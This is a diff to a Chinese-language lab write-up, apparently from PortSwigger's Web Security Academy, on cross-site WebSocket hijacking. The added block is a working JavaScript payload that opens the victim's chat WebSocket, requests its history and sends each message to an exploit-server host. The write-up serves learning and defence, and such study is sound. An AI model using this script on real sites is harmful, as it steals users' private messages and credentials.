@@ -85,6 +85,18 @@ Upgrade: websocket
 ### 例2：跨站点 WebSocket 劫持
 该题是没有做csrf防御，导致受害者的浏览器可以发起对目标网页WebSocket连接，用户点击攻击者 exploit server 上的页面 URL，然后触发其中payload，建立连接，利用READY获取所有聊天内容。获得用户账号密码
 ![2026_12_14_2.png](https://fastly.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_14_2.png)
+```js
+<script>
+    var ws = new WebSocket('wss://0afa001d04bb0b8f813dd57a0051001c.web-security-academy.net/chat');
+    ws.onopen = function() {
+        ws.send("READY");
+    };
+    ws.onmessage = function(event) {
+        fetch('https://exploit-0af1004704340b708197d49301fc00b8.exploit-server.net/exploit?d='
+              + encodeURIComponent(event.data));
+    };
+</script>
+```
 ![2026_12_14_3.png](https://fastly.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_14_3.png)
 ![2026_12_14_4.png](https://fastly.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_14_4.png)
 ## 如何保护 WebSocket 连接
